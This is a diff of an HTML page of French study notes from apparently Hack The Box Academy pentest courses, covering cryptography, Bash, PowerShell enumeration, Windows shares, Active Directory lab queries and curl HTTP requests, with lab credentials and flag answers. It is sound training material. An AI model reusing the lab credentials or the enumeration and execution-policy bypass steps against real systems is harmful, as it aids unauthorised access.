 <pre><span></span><code><span class="c1"># Chiffrer</span>
 openssl<span class="w"> </span>enc<span class="w"> </span>-aes-256-cbc<span class="w"> </span>-pbkdf2<span class="w"> </span>-salt<span class="w"> </span><span class="se">\</span>
@@ -838,7 +820,7 @@ openssl<span class="w"> </span>enc<span class="w"> </span>-d<span class="w"> </s
 <span class="w">  </span>-in<span class="w"> </span>secret.txt.enc<span class="w"> </span>-out<span class="w"> </span>secret_decrypted.txt
 </code></pre>
 </div>
-<h2>DES, 3DES et AES</h2>
+<h3>DES, 3DES et AES</h3>
 <ul>
 <li><strong>DES</strong> : 56 bits de clé → aujourd’hui <strong>cassable</strong> par brute force.</li>
 <li><strong>3DES</strong> : appliqué 3 fois → plus robuste mais lent, et considéré comme <strong>legacy</strong>.</li>
@@ -850,7 +832,7 @@ openssl<span class="w"> </span>enc<span class="w"> </span>-d<span class="w"> </s
 <li>chiffrage disque (BitLocker, LUKS).</li>
 </ul></li>
 </ul>
-<h2>Modes de chiffrement</h2>
+<h3>Modes de chiffrement</h3>
 <p>AES est un <strong>bloc</strong> de 128 bits ; les <strong>modes</strong> définissent comment on chiffre plusieurs blocs :</p>
 <ul>
 <li><strong>ECB</strong> : mêmes blocs → mêmes chiffrés, fuit les patterns → à éviter.</li>
@@ -861,7 +843,7 @@ openssl<span class="w"> </span>enc<span class="w"> </span>-d<span class="w"> </s
 <li>Très utilisé dans TLS modernes (<code>AES-GCM</code>), IPsec, VPN.</li>
 </ul></li>
 </ul>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Linux Fundamentals</strong></summary><div class="indented"><h2>Web Recon avec <code>curl</code></h2>
+</div></details><details class="writeup-section" id="section-linux-fundamentals"><summary><strong>Linux Fundamentals</strong></summary><div class="indented"><h2>Web Recon avec <code>curl</code></h2>
 <div class="codehilite">
 <pre><span></span><code><span class="c1"># Récupérer code source et extraire les chemins uniques</span>
 curl<span class="w"> </span>-s<span class="w"> </span>https://www.inlanefreight.com<span class="w"> </span><span class="se">\</span>
@@ -924,7 +906,7 @@ sudo<span class="w"> </span>docker<span class="w"> </span>logs<span class="w"> <
 systemctl<span class="w"> </span>status<span class="w"> </span>dconf.service
 </code></pre>
 </div>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Introduction to Bash Scripting</strong></summary><div class="indented"><h2>Pourquoi Bash est important en pentest</h2>
+</div></details><details class="writeup-section" id="section-introduction-to-bash-scripting"><summary><strong>Introduction to Bash Scripting</strong></summary><div class="indented"><h3>Pourquoi Bash est important en pentest</h3>
 <p>Bash (<strong>Bourne Again Shell</strong>) est le shell et langage de script standard sur la plupart des systèmes Unix/Linux.</p>
 <p>En pentest / privesc, il sert à :</p>
 <ul>
@@ -940,7 +922,7 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 ./script.sh<span class="w"> </span>&lt;args&gt;<span class="w">         </span><span class="c1"># si exécutable + shebang correct</span>
 </code></pre>
 </div>
-<h2>Structure d’un script Bash (exemple : CIDR.sh)</h2>
+<h3>Structure d’un script Bash (exemple : CIDR.sh)</h3>
 <p>Le script <strong>CIDR.sh</strong> est un bon exemple “réel” :</p>
 <ol>
 <li><strong>Vérification des arguments</strong></li>
@@ -974,8 +956,8 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 </ul></li>
 <li><strong>Variable classique</strong> : <code>domain=$1</code>.</li>
 </ul>
-<h2>Arguments, variables et tableaux</h2>
-<h3>Arguments &amp; variables spéciales</h3>
+<h3>Arguments, variables et tableaux</h3>
+<h4>Arguments &amp; variables spéciales</h4>
 <p>Bash fournit des variables pré-définies pour les arguments :</p>
 <ul>
 <li><code>$0</code> : nom du script</li>
@@ -1000,7 +982,7 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 <blockquote>
 <p>Important : pas d’espace autour du = ; sinon Bash interprète ça comme une commande.</p>
 </blockquote>
-<h3>Tableaux</h3>
+<h4>Tableaux</h4>
 <p>Les tableaux permettent de stocker plusieurs valeurs dans une seule variable :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="nv">domains</span><span class="o">=(</span>www.inlanefreight.com<span class="w"> </span>ftp.inlanefreight.com<span class="w"> </span>vpn.inlanefreight.com<span class="o">)</span>
@@ -1016,8 +998,8 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 <span class="nb">echo</span><span class="w"> </span><span class="s2">"</span><span class="si">${</span><span class="nv">domains</span><span class="p">[1]</span><span class="si">}</span><span class="s2">"</span><span class="w">    </span><span class="c1"># www2.inlanefreight.com</span>
 </code></pre>
 </div>
-<h2>Exécution conditionnelle &amp; opérateurs de comparaison</h2>
-<h3>If / elif / else</h3>
+<h3>Exécution conditionnelle &amp; opérateurs de comparaison</h3>
+<h4>If / elif / else</h4>
 <p>Les blocs <code>if</code> permettent d’exécuter certaines commandes seulement si la condition est vraie :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="k">if</span><span class="w"> </span><span class="o">[</span><span class="w"> </span><span class="s2">"</span><span class="nv">$value</span><span class="s2">"</span><span class="w"> </span>-gt<span class="w"> </span><span class="m">10</span><span class="w"> </span><span class="o">]</span><span class="p">;</span><span class="w"> </span><span class="k">then</span>
@@ -1034,7 +1016,7 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 <li><strong><code>if</code> seul</strong></li>
 <li><strong><code>if … elif … else … fi</code></strong> pour plusieurs cas</li>
 </ul>
-<h3>Types d’opérateurs</h3>
+<h4>Types d’opérateurs</h4>
 <ul>
 <li><strong>Integer (<code>[ ]</code>)</strong>
 <ul>
@@ -1063,7 +1045,7 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 <span class="k">fi</span>
 </code></pre>
 </div>
-<h2>Arithmétique &amp; longueur de variables</h2>
+<h3>Arithmétique &amp; longueur de variables</h3>
 <p>Bash sait faire de l’arithmétique simple :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="nb">echo</span><span class="w"> </span><span class="k">$((</span><span class="m">10</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="m">10</span><span class="k">))</span><span class="w">   </span><span class="c1"># 20</span>
@@ -1077,8 +1059,8 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 <span class="nb">echo</span><span class="w"> </span><span class="si">${#</span><span class="nv">var</span><span class="si">}</span><span class="w">        </span><span class="c1"># 10</span>
 </code></pre>
 </div>
-<h2>Entrées / sorties : <code>read</code>, redirections et <code>tee</code></h2>
-<h3>Input utilisateur</h3>
+<h3>Entrées / sorties : <code>read</code>, redirections et <code>tee</code></h3>
+<h4>Input utilisateur</h4>
 <p><code>read</code> permet de demander une saisie interactive :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="nb">read</span><span class="w"> </span>-p<span class="w"> </span><span class="s2">"Select your option: "</span><span class="w"> </span>opt
@@ -1094,7 +1076,7 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 <span class="k">esac</span>
 </code></pre>
 </div>
-<h3>Redirections &amp; <code>tee</code></h3>
+<h4>Redirections &amp; <code>tee</code></h4>
 <p>Plutôt que de rediriger la sortie vers un fichier <strong>ou</strong> vers l’écran, <code>tee</code> fait les deux :</p>
 <div class="codehilite">
 <pre><span></span><code>whois<span class="w"> </span><span class="s2">"</span><span class="nv">$ip</span><span class="s2">"</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>grep<span class="w"> </span><span class="s2">"CIDR"</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>tee<span class="w"> </span>-a<span class="w"> </span>CIDR.txt
@@ -1104,8 +1086,8 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 <li>Tu vois le résultat en live dans le terminal</li>
 <li>Il est enregistré en même temps dans le fichier (avec <code>a</code> pour <em>append</em>)</li>
 </ul>
-<h2>Boucles : for / while / until</h2>
-<h3><code>for</code></h3>
+<h3>Boucles : for / while / until</h3>
+<h4><code>for</code></h4>
 <p>Très utile pour boucler sur :</p>
 <ul>
 <li>une liste de valeurs</li>
@@ -1123,7 +1105,7 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 <li>parcourir la liste d’IP pour faire les <code>whois</code></li>
 <li>parcourir le range CIDR pour ping toutes les IP</li>
 </ul>
-<h3><code>while</code></h3>
+<h4><code>while</code></h4>
 <p>S’exécute <strong>tant que</strong> la condition est vraie :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="nv">counter</span><span class="o">=</span><span class="m">0</span>
@@ -1149,7 +1131,7 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 <span class="k">done</span>
 </code></pre>
 </div>
-<h3><code>until</code></h3>
+<h4><code>until</code></h4>
 <p>Même principe que <code>while</code>, mais l’inverse :</p>
 <ul>
 <li><code>while</code> → boucle tant que la condition est <strong>vraie</strong></li>
@@ -1163,7 +1145,7 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 <span class="k">done</span>
 </code></pre>
 </div>
-<h2>Branches : <code>case</code> (switch–case)</h2>
+<h3>Branches : <code>case</code> (switch–case)</h3>
 <p>Alternative à <code>if/elif/else</code> quand tu compares une variable à des valeurs fixes :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="k">case</span><span class="w"> </span><span class="nv">$opt</span><span class="w"> </span><span class="k">in</span>
@@ -1180,8 +1162,8 @@ sh<span class="w"> </span>script.sh<span class="w"> </span>&lt;args&gt;<span cla
 <li><code>3</code> → les deux</li>
 <li>autre → quitter</li>
 </ul>
-<h2>Fonctions &amp; codes de retour</h2>
-<h3>Fonctions</h3>
+<h3>Fonctions &amp; codes de retour</h3>
+<h4>Fonctions</h4>
 <p>Deux syntaxes équivalentes :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="k">function</span><span class="w"> </span>name<span class="w"> </span><span class="o">{</span>
@@ -1213,7 +1195,7 @@ print_pars<span class="w"> </span><span class="s2">"First"</span><span class="w"
 <li><code>function network_range { … }</code></li>
 <li><code>function ping_host { … }</code></li>
 </ul>
-<h3>Codes de retour &amp; <code>$?</code></h3>
+<h4>Codes de retour &amp; <code>$?</code></h4>
 <p>Chaque fonction ou commande retourne un <strong>exit code</strong> :</p>
 <ul>
 <li><code>0</code> → succès</li>
@@ -1241,7 +1223,7 @@ myfunc<span class="w"> </span><span class="s2">"arg"</span>
 <pre><span></span><code><span class="nv">result</span><span class="o">=</span><span class="k">$(</span>myfunc<span class="w"> </span><span class="s2">"arg"</span><span class="k">)</span>
 </code></pre>
 </div>
-<h2>Debugging Bash</h2>
+<h3>Debugging Bash</h3>
 <p>Bash fournit deux options très pratiques pour <strong>débugger</strong> :</p>
 <ul>
 <li><code>x</code> : montre chaque commande exécutée, arguments inclus</li>
@@ -1259,7 +1241,7 @@ bash<span class="w"> </span>-x<span class="w"> </span>-v<span class="w"> </span>
 <li>les valeurs des variables</li>
 <li>où le script sort / plante</li>
 </ul>
-<h2>Ce que j’ai retenu pour la pratique (pentest / admin)</h2>
+<h3>Ce que j’ai retenu pour la pratique (pentest / admin)</h3>
 <ul>
 <li>Bash permet de <strong>prototyper très vite</strong> des petits outils (comme <code>CIDR.sh</code>) pour :
 <ul>
@@ -1282,8 +1264,8 @@ bash<span class="w"> </span>-x<span class="w"> </span>-v<span class="w"> </span>
 <li>lancer avec <code>bash -x script.sh</code> pour voir ce qui se passe réellement.</li>
 </ul></li>
 </ul>
-<h2>windows fundamentals</h2>
-<h1>Connexion &amp; outils</h1>
+<h3>windows fundamentals</h3>
+<h2>Connexion &amp; outils</h2>
 <div class="codehilite">
 <pre><span></span><code><span class="c1"># Depuis Pwnbox (Linux) — RDP</span>
 xfreerdp<span class="w"> </span>/v:&lt;IP&gt;<span class="w"> </span>/u:htb-student<span class="w"> </span>/p:Academy_WinFun!
@@ -1299,7 +1281,7 @@ xfreerdp<span class="w"> </span>/v:&lt;IP&gt;<span class="w"> </span>/u:htb-stud
 <span class="nb">Start-Process</span> <span class="n">powershell</span> <span class="n">-Verb</span> <span class="n">RunAs</span>
 </code></pre>
 </div>
-<h1>Version Windows &amp; Build Number</h1>
+<h2>Version Windows &amp; Build Number</h2>
 <div class="codehilite">
 <pre><span></span><code><span class="c"># Build Number</span>
 <span class="nb">Get-CimInstance</span> <span class="n">Win32_OperatingSystem</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">BuildNumber</span>
@@ -1309,7 +1291,7 @@ xfreerdp<span class="w"> </span>/v:&lt;IP&gt;<span class="w"> </span>/u:htb-stud
 <span class="p">(</span><span class="nv">$os</span><span class="p">.</span><span class="n">Caption</span> <span class="o">-match</span> <span class="s1">'Windows \d+'</span><span class="p">)&gt;</span><span class="nv">$null</span><span class="p">;</span> <span class="nv">$matches</span><span class="p">[</span><span class="n">0</span><span class="p">]</span>
 </code></pre>
 </div>
-<h1>OS Structure — Dossier “non-standard” &amp; flag</h1>
+<h2>OS Structure — Dossier “non-standard” &amp; flag</h2>
 <div class="codehilite">
 <pre><span></span><code><span class="c"># Lister racine C:\</span>
 <span class="nb">Get-ChildItem</span> <span class="n">C</span><span class="p">:\</span> <span class="n">-Force</span> <span class="n">-Directory</span>
@@ -1321,7 +1303,7 @@ xfreerdp<span class="w"> </span>/v:&lt;IP&gt;<span class="w"> </span>/u:htb-stud
 <span class="nb">Get-ChildItem</span> <span class="nv">$odd</span><span class="p">.</span><span class="n">FullName</span> <span class="n">-Recurse</span> <span class="o">-File</span> <span class="n">-Force</span> <span class="p">|</span> <span class="nb">Where-Object</span> <span class="n">Name</span> <span class="o">-match</span> <span class="s1">'flag'</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">-First</span> <span class="n">1</span> <span class="n">-Expand</span> <span class="n">FullName</span> <span class="p">|</span> <span class="nb">Get-Content</span>
 </code></pre>
 </div>
-<h1>NTFS — Qui a Full Control sur <code>C:\Users</code></h1>
+<h2>NTFS — Qui a Full Control sur <code>C:\Users</code></h2>
 <div class="codehilite">
 <pre><span></span><code><span class="c"># Vue rapide</span>
 <span class="n">icacls</span> <span class="n">C</span><span class="p">:\</span><span class="n">Users</span>
@@ -1338,7 +1320,7 @@ xfreerdp<span class="w"> </span>/v:&lt;IP&gt;<span class="w"> </span>/u:htb-stud
   <span class="p">}</span>
 </code></pre>
 </div>
-<h1>NTFS vs Share Permissions — Créer &amp; tester le partage</h1>
+<h2>NTFS vs Share Permissions — Créer &amp; tester le partage</h2>
 <div class="codehilite">
 <pre><span></span><code><span class="c"># Créer le dossier à partager (exemple)</span>
 <span class="nv">$sharePath</span> <span class="p">=</span> <span class="s2">"$env:USERPROFILE\Desktop\Company Data"</span>
@@ -1367,7 +1349,7 @@ sudo<span class="w"> </span>apt-get<span class="w"> </span>install<span class="w
 sudo<span class="w"> </span>mount<span class="w"> </span>-t<span class="w"> </span>cifs<span class="w"> </span>-o<span class="w"> </span><span class="nv">username</span><span class="o">=</span>htb-student,password<span class="o">=</span>Academy_WinFun!<span class="w"> </span><span class="s2">"//&lt;IP&gt;/Company Data"</span><span class="w"> </span>~/Desktop/CompanyData
 </code></pre>
 </div>
-<h1>Services &amp; Processus — “update” non-standard &amp; exécutable</h1>
+<h2>Services &amp; Processus — “update” non-standard &amp; exécutable</h2>
 <div class="codehilite">
 <pre><span></span><code><span class="c"># Lister services "update-like" en cours</span>
 <span class="nb">Get-CimInstance</span> <span class="n">Win32_Service</span> <span class="n">-Filter</span> <span class="s2">"State='Running'"</span> <span class="p">|</span>
@@ -1379,7 +1361,7 @@ sudo<span class="w"> </span>mount<span class="w"> </span>-t<span class="w"> </sp
 <span class="p">(</span><span class="nv">$svc</span><span class="p">.</span><span class="n">PathName</span> <span class="o">-replace</span> <span class="s1">'^"?(.*?\.exe).*$'</span><span class="p">,</span> <span class="s1">'$1'</span><span class="p">)</span> <span class="p">|</span> <span class="nb">Split-Path</span> <span class="n">-Leaf</span>
 </code></pre>
 </div>
-<h1>Interagir avec l’OS — alias &amp; Execution Policy</h1>
+<h2>Interagir avec l’OS — alias &amp; Execution Policy</h2>
 <div class="codehilite">
 <pre><span></span><code><span class="c"># Alias pointant vers ipconfig.exe</span>
 <span class="nb">Get-Alias</span> <span class="p">|</span> <span class="nb">Where-Object</span> <span class="n">Definition</span> <span class="o">-match</span> <span class="s1">'ipconfig(\.exe)?$'</span>   <span class="c"># =&gt; ifconfig -&gt; ipconfig.exe</span>
@@ -1395,7 +1377,7 @@ sudo<span class="w"> </span>mount<span class="w"> </span>-t<span class="w"> </sp
 <span class="nb">Set-ExecutionPolicy</span> <span class="n">Bypass</span> <span class="n">-Scope</span> <span class="k">Process</span> <span class="n">-Force</span>
 </code></pre>
 </div>
-<h1>WMI — Serial Number</h1>
+<h2>WMI — Serial Number</h2>
 <div class="codehilite">
 <pre><span></span><code><span class="c"># Serial de l’OS (souvent attendu dans la page WMI)</span>
 <span class="p">(</span><span class="nb">Get-CimInstance</span> <span class="n">Win32_OperatingSystem</span><span class="p">).</span><span class="n">SerialNumber</span>
@@ -1406,7 +1388,7 @@ sudo<span class="w"> </span>mount<span class="w"> </span>-t<span class="w"> </sp
 <span class="n">wmic</span> <span class="n">bios</span> <span class="n">get</span> <span class="n">serialnumber</span>
 </code></pre>
 </div>
-<h1>Windows Security — SID d’un user &amp; applis démarrage (désactivées)</h1>
+<h2>Windows Security — SID d’un user &amp; applis démarrage (désactivées)</h2>
 <div class="codehilite">
 <pre><span></span><code><span class="c"># SID utilisateur (ex: bob.smith)</span>
 <span class="n">wmic</span> <span class="n">useraccount</span> <span class="nb">where </span><span class="n">name</span><span class="p">=</span><span class="s1">'bob.smith'</span> <span class="n">get</span> <span class="n">name</span><span class="p">,</span><span class="n">sid</span>
@@ -1431,7 +1413,7 @@ sudo<span class="w"> </span>mount<span class="w"> </span>-t<span class="w"> </sp
   <span class="nb">Select-Object</span> <span class="n">Name</span><span class="p">,</span><span class="n">Value</span>
 </code></pre>
 </div>
-<h1>Skills Assessment — Script complet (admin) étapes 1→8</h1>
+<h2>Skills Assessment — Script complet (admin) étapes 1→8</h2>
 <blockquote>
 <p>Ouvre PowerShell en admin puis colle :</p>
 </blockquote>
@@ -1493,7 +1475,7 @@ sudo<span class="w"> </span>mount<span class="w"> </span>-t<span class="w"> </sp
 <span class="n">icacls</span> <span class="s2">"$root"</span> <span class="p">/</span><span class="n">reset</span> <span class="p">/</span><span class="n">T</span>
 </code></pre>
 </div>
-<h1>Divers utiles</h1>
+<h2>Divers utiles</h2>
 <div class="codehilite">
 <pre><span></span><code><span class="c"># Ouvrir l’Event Viewer (GUI)</span>
 <span class="n">eventvwr</span><span class="p">.</span><span class="n">msc</span>
@@ -1502,7 +1484,7 @@ sudo<span class="w"> </span>mount<span class="w"> </span>-t<span class="w"> </sp
 <span class="c"># Clic droit dossier -&gt; Properties -&gt; Security</span>
 </code></pre>
 </div>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Introduction to Windows Command Line</strong></summary><div class="indented"><h2>Environnement</h2>
+</div></details><details class="writeup-section" id="section-introduction-to-windows-command-line"><summary><strong>Introduction to Windows Command Line</strong></summary><div class="indented"><h2>Environnement</h2>
 <ul>
 <li><strong>Target (Workstation)</strong> : <code>10.129.204.9</code> — <code>ACADEMY-ICL-SKILLS11</code></li>
 <li><strong>Domain Controller (DC)</strong> : <code>172.16.5.155</code> — <code>ACADEMY-ICL-DC</code></li>
@@ -1726,8 +1708,8 @@ ssh<span class="w"> </span>user7@172.16.5.155
 </code></pre>
 </div>
 <p>La valeur renvoyée (nom du compte AD) = <strong>flag user10</strong> (réponse finale).</p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Web Requests</strong></summary><div class="indented"><p><figure class="image"><a href="../static/image/cjca/url_structure.png"><img alt="" src="../static/image/cjca/url_structure.png"/></a></figure></p>
-<h3>Structure d’une URL</h3>
+</div></details><details class="writeup-section" id="section-web-requests"><summary><strong>Web Requests</strong></summary><div class="indented"><figure class="image"><a href="../static/image/cjca/url_structure.png"><img alt="Illustration — Web Requests" decoding="async" height="480" loading="lazy" src="../static/image/cjca/url_structure.png" width="1940"/></a></figure>
+<h4>Structure d’une URL</h4>
 <p>Une URL est composée de plusieurs éléments :</p>
 <div class="codehilite"><pre><code>http://admin:password@inlanefreight.com:80/dashboard.php?login=true#status
 
@@ -1778,8 +1760,8 @@ ssh<span class="w"> </span>user7@172.16.5.155
 </tr>
 </tbody>
 </table>
-<p><figure class="image"><a href="../static/image/cjca/HTTPS_Flow.webp"><img alt="" src="../static/image/cjca/HTTPS_Flow.webp"/></a></figure></p>
-<h3>Fonctionnement HTTP</h3>
+<figure class="image"><a href="../static/image/cjca/HTTPS_Flow.webp"><img alt="Illustration — Web Requests" decoding="async" height="1761" loading="lazy" src="../static/image/cjca/HTTPS_Flow.webp" width="2048"/></a></figure>
+<h4>Fonctionnement HTTP</h4>
 <ol>
 <li>Résolution DNS → obtention de l’IP</li>
 <li>Envoi d’un <strong>GET /</strong> vers le port 80</li>
@@ -1791,7 +1773,7 @@ ssh<span class="w"> </span>user7@172.16.5.155
 </ul></li>
 <li>Le navigateur interprète le contenu</li>
 </ol>
-<h3>cURL – premières commandes</h3>
+<h4>cURL – premières commandes</h4>
 <p>Afficher une page :</p>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>inlanefreight.com
@@ -1812,26 +1794,26 @@ ssh<span class="w"> </span>user7@172.16.5.155
 <pre><span></span><code>curl<span class="w"> </span>-h
 </code></pre>
 </div>
-<p><figure class="image"><a href="../static/image/cjca/HTTPS_Flow.png"><img alt="" src="../static/image/cjca/HTTPS_Flow.png"/></a></figure></p>
-<h1><strong>HTTPS</strong></h1>
-<h3>Pourquoi HTTPS ?</h3>
+<figure class="image"><a href="../static/image/cjca/HTTPS_Flow.png"><img alt="Illustration — Web Requests" decoding="async" height="1960" loading="lazy" src="../static/image/cjca/HTTPS_Flow.png" width="2280"/></a></figure>
+<h2><strong>HTTPS</strong></h2>
+<h4>Pourquoi HTTPS ?</h4>
 <p>HTTP = clair → mots de passe lisibles.</p>
 <p>HTTPS = chiffrement TLS → données illisibles.</p>
-<h3>Certificat invalide → cURL refuse.</h3>
+<h4>Certificat invalide → cURL refuse.</h4>
 <p>Bypass :</p>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>-k<span class="w"> </span>https://site-avec-mauvais-certificat.com
 </code></pre>
 </div>
-<h1><strong>HTTP Requests &amp; Responses</strong></h1>
-<h3>Requête HTTP GET</h3>
+<h2><strong>HTTP Requests &amp; Responses</strong></h2>
+<h4>Requête HTTP GET</h4>
 <div class="codehilite"><pre><code>GET /users/login.html HTTP/1.1
 Host: inlanefreight.com
 User-Agent: Mozilla/5.0
 Cookie: PHPSESSID=xxx
 
 </code></pre></div>
-<h3>Réponse HTTP</h3>
+<h4>Réponse HTTP</h4>
 <div class="codehilite"><pre><code>HTTP/1.1 200 OK
 Server: Apache/2.4.41
 Content-Type: text/html
@@ -1839,13 +1821,13 @@ Content-Type: text/html
 &lt;HTML&gt;...&lt;/HTML&gt;
 
 </code></pre></div>
-<h3>Voir la requête + réponse avec cURL</h3>
+<h4>Voir la requête + réponse avec cURL</h4>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>-v<span class="w"> </span>http://inlanefreight.com
 </code></pre>
 </div>
-<h1><strong>HTTP Headers</strong></h1>
-<h3>Catégories :</h3>
+<h2><strong>HTTP Headers</strong></h2>
+<h4>Catégories :</h4>
 <ul>
 <li><strong>General Headers</strong></li>
 <li><strong>Entity Headers</strong></li>
@@ -1888,7 +1870,7 @@ Content-Type: text/html
 </tr>
 </tbody>
 </table>
-<h3>Voir uniquement les headers :</h3>
+<h4>Voir uniquement les headers :</h4>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>-I<span class="w"> </span>http://site.com
 </code></pre>
@@ -1903,8 +1885,8 @@ Content-Type: text/html
 <pre><span></span><code>curl<span class="w"> </span>-A<span class="w"> </span><span class="s2">"Mozilla/5.0"</span><span class="w"> </span>site.com
 </code></pre>
 </div>
-<h1><strong>HTTP Methods &amp; Status Codes</strong></h1>
-<h3>Méthodes essentielles</h3>
+<h2><strong>HTTP Methods &amp; Status Codes</strong></h2>
+<h4>Méthodes essentielles</h4>
 <table class="simple-table">
 <thead>
 <tr>
@@ -1935,7 +1917,7 @@ Content-Type: text/html
 </tr>
 </tbody>
 </table>
-<h3>Codes HTTP</h3>
+<h4>Codes HTTP</h4>
 <table class="simple-table">
 <thead>
 <tr>
@@ -1970,8 +1952,8 @@ Content-Type: text/html
 </tr>
 </tbody>
 </table>
-<h1><strong>GET + HTTP Basic Auth</strong></h1>
-<p><figure class="image"><a href="../static/image/cjca/raw_request.png"><img alt="" src="../static/image/cjca/raw_request.png"/></a></figure></p>
+<h2><strong>GET + HTTP Basic Auth</strong></h2>
+<figure class="image"><a href="../static/image/cjca/raw_request.png"><img alt="Illustration — Web Requests" decoding="async" height="961" loading="lazy" src="../static/image/cjca/raw_request.png" width="1981"/></a></figure>
 <p>Le serveur protège une page via <strong>Basic Auth</strong> :</p>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>-u<span class="w"> </span>admin:admin<span class="w"> </span>http://IP:PORT/
@@ -1992,7 +1974,7 @@ Content-Type: text/html
 
 </code></pre></div>
 <p>(base64 → admin:admin)</p>
-<h1><strong>GET parameters – Search</strong></h1>
+<h2><strong>GET parameters – Search</strong></h2>
 <p>Exemple :</p>
 <div class="codehilite"><pre><code>/search.php?search=le
 
@@ -2003,7 +1985,7 @@ Content-Type: text/html
 <span class="w">  </span>-H<span class="w"> </span><span class="s2">"Authorization: Basic YWRtaW46YWRtaW4="</span>
 </code></pre>
 </div>
-<h1><strong>POST – Login Form + Cookies</strong></h1>
+<h2><strong>POST – Login Form + Cookies</strong></h2>
 <p>Exemple login :</p>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>-X<span class="w"> </span>POST<span class="w"> </span>-d<span class="w"> </span><span class="s2">"username=admin&amp;password=admin"</span><span class="w"> </span>http://IP:PORT/
@@ -2023,7 +2005,7 @@ Content-Type: text/html
 <pre><span></span><code>curl<span class="w"> </span>-b<span class="w"> </span><span class="s2">"PHPSESSID=xxxxx"</span><span class="w"> </span>http://IP:PORT/
 </code></pre>
 </div>
-<h1><strong>POST JSON Requests</strong></h1>
+<h2><strong>POST JSON Requests</strong></h2>
 <p>Search avec JSON :</p>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">"http://IP:PORT/search.php"</span><span class="w"> </span><span class="se">\</span>
@@ -2032,8 +2014,8 @@ Content-Type: text/html
 <span class="w">     </span>-d<span class="w"> </span><span class="s1">'{"search":"london"}'</span>
 </code></pre>
 </div>
-<h1><strong>CRUD API (Create, Read, Update, Delete)</strong></h1>
-<h3>READ</h3>
+<h2><strong>CRUD API (Create, Read, Update, Delete)</strong></h2>
+<h4>READ</h4>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>http://IP:PORT/api.php/city/london
 </code></pre>
@@ -2043,26 +2025,26 @@ Content-Type: text/html
 <pre><span></span><code>curl<span class="w"> </span>-s<span class="w"> </span>http://IP:PORT/api.php/city/london<span class="w"> </span><span class="p">|</span><span class="w"> </span>jq
 </code></pre>
 </div>
-<h3>CREATE (POST)</h3>
+<h4>CREATE (POST)</h4>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>-X<span class="w"> </span>POST<span class="w"> </span>http://IP:PORT/api.php/city/<span class="w"> </span><span class="se">\</span>
 <span class="w">     </span>-H<span class="w"> </span><span class="s2">"Content-Type: application/json"</span><span class="w"> </span><span class="se">\</span>
 <span class="w">     </span>-d<span class="w"> </span><span class="s1">'{"city_name":"HTB_City","country_name":"HTB"}'</span>
 </code></pre>
 </div>
-<h3>UPDATE (PUT)</h3>
+<h4>UPDATE (PUT)</h4>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>-X<span class="w"> </span>PUT<span class="w"> </span>http://IP:PORT/api.php/city/london<span class="w"> </span><span class="se">\</span>
 <span class="w">     </span>-H<span class="w"> </span><span class="s2">"Content-Type: application/json"</span><span class="w"> </span><span class="se">\</span>
 <span class="w">     </span>-d<span class="w"> </span><span class="s1">'{"city_name":"flag","country_name":"HTB"}'</span>
 </code></pre>
 </div>
-<h3>DELETE</h3>
+<h4>DELETE</h4>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>-X<span class="w"> </span>DELETE<span class="w"> </span>http://IP:PORT/api.php/city/flag
 </code></pre>
 </div>
-<h3>Obtenir le flag via CRUD</h3>
+<h4>Obtenir le flag via CRUD</h4>
 <p>Mettre à jour une ville → name="flag"</p>
 <p>Supprimer n’importe quelle ville</p>
 <p>Lire /city/flag</p>
@@ -2070,8 +2052,32 @@ Content-Type: text/html
 <pre><span></span><code>curl<span class="w"> </span>http://IP:PORT/api.php/city/flag
 </code></pre>
 </div>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Introduction to Web Applications</strong></summary><div class="indented"><p></p>
-<details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Risques &amp; enjeux de sécurité</strong></summary><div class="indented"><p>Les web apps exposent une <strong>surface d’attaque énorme</strong>, accessible mondialement.</p>
